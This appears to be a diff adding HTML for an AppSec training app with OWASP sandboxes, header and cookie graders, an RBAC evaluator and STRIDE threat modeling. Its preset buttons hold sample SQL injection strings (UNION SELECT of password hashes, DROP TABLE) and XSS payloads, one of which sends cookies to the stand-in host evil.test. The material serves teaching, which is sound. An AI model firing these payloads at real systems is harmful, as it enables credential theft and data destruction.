+          <div class="view-head">
+            <div>
+              <h2>OWASP Top 10 (2021) &amp; AppSec Sandboxes</h2>
+              <p>Searchable OWASP matrix with Vulnerable vs Secure code, plus safe interactive sandboxes for <strong>SQL Injection</strong>, <strong>XSS</strong>, and <strong>HTTP Security Headers</strong>.</p>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>OWASP Top 10 (2021) — Click a row to inspect code</span>
+              <input id="owaspSearch" type="search" placeholder="Search SQLi, SSRF, CWE, JWT..." style="width:240px" />
+            </div>
+            <div class="card-body table-wrap" style="max-height:260px;overflow-y:auto">
+              <table class="mono-table">
+                <thead><tr><th>ID</th><th>Category</th><th>Severity</th><th>CWE</th><th>Primary Defense</th></tr></thead>
+                <tbody id="owaspBody"></tbody>
+              </table>
+            </div>
+            <div class="card-body" style="border-top:1px solid var(--border)">
+              <div id="owaspDetailHead" class="mb-8"></div>
+              <div class="grid-2">
+                <div><span class="tag err mb-8">Vulnerable Pattern</span><pre id="owaspVuln" class="code-block"></pre></div>
+                <div><span class="tag ok mb-8">Secure Fix</span><pre id="owaspSafe" class="code-block"></pre></div>
+              </div>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div class="card">
+              <div class="card-head"><span>SQL Injection vs Parameterized Query Sandbox</span></div>
+              <div class="card-body">
+                <div class="row-gap mb-8">
+                  <button class="btn btn-ghost btn-xs sqli-preset" data-p="admin">admin</button>
+                  <button class="btn btn-danger btn-xs sqli-preset" data-p="' OR '1'='1">' OR '1'='1</button>
+                  <button class="btn btn-danger btn-xs sqli-preset" data-p="admin'--">admin'--</button>
+                  <button class="btn btn-danger btn-xs sqli-preset" data-p="' UNION SELECT id, password_hash, role FROM users--">UNION SELECT</button>
+                  <button class="btn btn-danger btn-xs sqli-preset" data-p="'; DROP TABLE users;--">DROP TABLE</button>
+                </div>
+                <div class="row-gap mb-8">
+                  <input id="sqliInput" type="text" class="full-input" style="flex:1" value="' OR '1'='1" />
+                  <button id="btnSqliTest" class="btn btn-accent btn-sm">Test</button>
+                </div>
+                <div id="sqliOut" class="box"></div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><span>XSS Escape vs Unsafe innerHTML (Safe Preview)</span></div>
+              <div class="card-body">
+                <div class="row-gap mb-8">
+                  <button class="btn btn-ghost btn-xs xss-preset" data-p="Hello Alice!">Normal</button>
+                  <button class="btn btn-danger btn-xs xss-preset" data-p="<script>alert(document.cookie)</script>">&lt;script&gt;</button>
+                  <button class="btn btn-danger btn-xs xss-preset" data-p="<img src=x onerror=&quot;fetch('https://evil.test/?c='+document.cookie)&quot;>">img onerror</button>
+                  <button class="btn btn-danger btn-xs xss-preset" data-p="<svg onload=alert(1)>">svg onload</button>
+                </div>
+                <div class="field mb-8">
+                  <label for="xssInput">Untrusted User Comment</label>
+                  <input id="xssInput" type="text" class="full-input" value="<script>alert(document.cookie)</script>" />
+                </div>
+                <div id="xssAnalysis" class="box mb-8"></div>
+                <div class="small muted mb-8">Safe Escaped Render (<code>textContent</code> — zero script execution):</div>
+                <div id="xssSafeRender" class="xss-preview mono"></div>
+              </div>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>HTTP Security Headers / CSP Builder &amp; Grader</span>
+              <div class="row-gap">
+                <button id="btnHdrAll" class="btn btn-run btn-xs">Enable Recommended</button>
+                <button id="btnHdrNone" class="btn btn-ghost btn-xs">Clear All</button>
+                <button id="btnHdrCopy" class="btn btn-accent btn-xs">Copy Headers</button>
+              </div>
+            </div>
+            <div class="card-body">
+              <div class="grid-main-side">
+                <div style="display:flex;flex-direction:column;gap:7px" id="hdrChecks"></div>
+                <div>
+                  <div class="row-gap mb-12" style="align-items:center">
+                    <div id="hdrGrade" class="grade-big ok">A+</div>
+                    <div>
+                      <div style="font-size:15px;font-weight:700;color:#f8fafc" id="hdrScoreLbl">Score: 100 / 100</div>
+                      <div class="small muted">Based on modern OWASP / Mozilla Observatory weights</div>
+                    </div>
+                  </div>
+                  <pre id="hdrOutput" class="code-block"></pre>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 8: Auth, Password Storage & RBAC ───────────────────────── -->
+        <div class="view" id="view-auth">
+          <div class="view-head">
+            <div>
+              <h2>Auth, Password Storage &amp; RBAC Lab</h2>
+              <p>Test server-side <strong>RBAC + ownership</strong> policies, compare password-hashing algorithms against GPU farms, and audit <strong>Cookie / CORS</strong> flags.</p>
+            </div>
+          </div>
+
+          <div class="grid-2">
+            <div class="card">
+              <div class="card-head"><span>RBAC / ABAC Policy Evaluator (Default Deny)</span></div>
+              <div class="card-body">
+                <div class="grid-form mb-12">
+                  <div class="field">
+                    <label for="rbacRole">Subject Role</label>
+                    <select id="rbacRole">
+                      <option value="guest">guest</option>
+                      <option value="user" selected>user</option>
+                      <option value="support">support</option>
+                      <option value="admin">admin</option>
+                    </select>
+                  </div>
+                  <div class="field">
+                    <label for="rbacRes">Resource</label>
+                    <select id="rbacRes">
+                      <option value="docs">docs</option>
+                      <option value="orders" selected>orders</option>
+                      <option value="profile">profile</option>
+                      <option value="audit">audit</option>
+                      <option value="users">users</option>
+                      <option value="keys">keys</option>
+                    </select>
+                  </div>
+                  <div class="field">
+                    <label for="rbacAct">Action</label>
+                    <select id="rbacAct">
+                      <option value="read" selected>read</option>
+                      <option value="write">write</option>
+                      <option value="delete">delete</option>
+                      <option value="rotate">rotate</option>
+                    </select>
+                  </div>
+                </div>
+                <label class="inline-lbl mb-12"><input id="rbacOwner" type="checkbox" checked style="accent-color:var(--green)" /> Resource belongs to this user (<code>ownerId === user.id</code>)</label>
+                <div id="rbacOut" class="callout ok"></div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head"><span>CORS, SameSite &amp; Session Cookie Security Checker</span><span id="cookieScoreTag" class="tag ok">100/100</span></div>
+              <div class="card-body">
+                <div class="row-gap mb-8">
+                  <label class="inline-lbl"><input id="ckHttpOnly" type="checkbox" checked /> HttpOnly</label>
+                  <label class="inline-lbl"><input id="ckSecure" type="checkbox" checked /> Secure</label>
+                  <label class="inline-lbl">SameSite:
+                    <select id="ckSameSite">
+                      <option value="Strict">Strict</option>
+                      <option value="Lax" selected>Lax</option>
+                      <option value="None">None</option>
+                    </select>
+                  </label>
+                </div>
+                <div class="row-gap mb-8">
+                  <label class="inline-lbl">CORS Origin:
+                    <select id="ckCorsOrigin">
+                      <option value="allowlist" selected>Explicit Allowlist</option>
+                      <option value="*">Wildcard (*)</option>
+                      <option value="reflect">Reflect req.Origin</option>
+                    </select>
+                  </label>
+                  <label class="inline-lbl"><input id="ckCorsCreds" type="checkbox" checked /> Allow-Credentials</label>
+                  <label class="inline-lbl">TTL(h): <input id="ckTtl" type="number" value="24" min="1" max="8760" class="num-input" style="width:74px" /></label>
+                </div>
+                <pre id="ckHeaderOut" class="code-block mb-8"></pre>
+                <div id="ckIssues" class="kv-list"></div>
+              </div>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head"><span>Password Hashing Algorithm Comparator (GPU Rig Attack Speed — Shorter Bar = Safer!)</span></div>
+            <div class="card-body">
+              <div id="hashCompBars" class="mb-12"></div>
+              <div class="table-wrap">
+                <table class="mono-table">
+                  <thead><tr><th>Algorithm</th><th>GPU Crack Speed</th><th>Memory Hard?</th><th>Verdict</th><th>Guidance</th></tr></thead>
+                  <tbody id="hashCompBody"></tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── LAB 9: Threat Modeling (STRIDE) & Defense-in-Depth ─────────── -->
+        <div class="view" id="view-threat">
+          <div class="view-head">
+            <div>
+              <h2>STRIDE Threat Modeling &amp; Defense-in-Depth</h2>
+              <p>Generate actionable <strong>STRIDE</strong> threat matrices per component, review <strong>Zero Trust Pillars</strong>, and track real-world crypto pitfalls.</p>
+            </div>
+          </div>
+
+          <div class="card">
+            <div class="card-head">
+              <span>Interactive STRIDE Threat Matrix Generator</span>
+              <div class="row-gap" id="strideTabs"></div>
+            </div>
+            <div class="card-body table-wrap">
+              <table class="mono-table">
+                <thead><tr><th>STRIDE</th><th>Category</th><th>Severity</th><th>Example Threat</th><th>Recommended Mitigation</th></tr></thead>
+                <tbody id="strideBody"></tbody>
+              </table>
+            </div>
+          </div>
+
+          <div class="grid-main-side">
+            <div class="card">
+              <div class="card-head"><span>Zero Trust Architecture Pillars (Never Trust, Always Verify)</span></div>
+              <div class="card-body">
+                <svg id="ztSvg" class="svg-box mb-12" viewBox="0 0 700 185" aria-label="Zero Trust Pillars"></svg>
+                <div class="grid-3" id="ztGrid"></div>
+              </div>
+            </div>
+
+            <div class="card">
+              <div class="card-head">
+                <span>Real-World Crypto Pitfalls Checklist</span>
+                <span id="pitfallPct" class="tag ok">0 / 10</span>
+              </div>
+              <div class="card-body" style="display:flex;flex-direction:column;gap:6px" id="pitfallList"></div>
+            </div>
+          </div>
+        </div>
+
+      </section>
+    </main>
+  </div>
+
+  <!-- Tutorial Modal -->
+  <div id="tutModal" class="modal-backdrop hidden" role="dialog" aria-modal="true" aria-label="Security Academy Tutorial">
+    <div class="modal-card tut-modal-card">
+      <div class="modal-head">
+        <div class="tut-head-title"><span class="tag">SECURITY ACADEMY</span><h2>Cryptography &amp; Security (18 Lessons)</h2></div>
+        <div class="tut-head-right"><span id="tutProgress" class="tab-meta">1 / 18</span><button id="btnCloseTut" class="btn btn-ghost btn-sm">&times; Close</button></div>
+      </div>
+      <div class="tut-layout">
+        <nav class="tut-sidebar">
+          <div class="tut-prog-wrap">
+            <div class="tut-prog-bar"><div class="tut-prog-fill" id="tutProgFill"></div></div>
+            <div class="tut-prog-meta"><span id="tutProgPct">0% complete</span><button id="btnResetTut" class="btn-link">Reset</button></div>
+          </div>
+          <div id="tutSidebar"></div>
+        </nav>
+        <div class="tut-main">
+          <div class="tut-scroll" id="tutContent"></div>
+          <div class="tut-footer">
+            <button id="btnTutPrev" class="btn btn-ghost btn-sm">&larr; Prev</button>
+            <button id="btnTutOpenLab" class="btn btn-run btn-sm">Open Live Lab</button>
+            <button id="btnTutNext" class="btn btn-accent btn-sm">Next &rarr;</button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Reference Modal -->
+  <div id="refModal" class="modal-backdrop hidden" role="dialog" aria-modal="true" aria-label="Security Reference">
+    <div class="modal-card ref-modal-card">
+      <div class="modal-head">
+        <div class="tut-head-title"><span class="tag">QUICK REF</span><h2>Algorithms, Key Lengths, OWASP &amp; Glossary</h2></div>
+        <button id="btnCloseRef" class="btn btn-ghost btn-sm">&times; Close</button>
+      </div>
+      <div class="ref-toolbar">
+        <input id="refSearch" type="search" class="ref-search" placeholder="Filter algorithms, key sizes, headers, terms..." />
+        <span id="refCount" class="tab-meta"></span>
+      </div>
+      <div class="ref-body" id="refBody"></div>
+    </div>
+  </div>
+
+  <!-- Command Palette -->
+  <div id="palModal" class="modal-backdrop hidden" role="dialog" aria-modal="true" aria-label="Quick Jump Palette">
+    <div class="modal-card pal-modal-card">
+      <input id="palInput" type="text" class="pal-input" placeholder="Jump to any lab, tool, or tutorial lesson... (Esc to close)" />
+      <div id="palList" class="pal-list"></div>
+    </div>
+  </div>
+
+  <div id="toastWrap" class="toast-wrap"></div>
+
+  <script src="js/engines.js"></script>
+  <script src="js/reference.js"></script>
+  <script src="js/tutorial.js"></script>
+  <script src="js/app.js"></script>
+</body>
+</html>
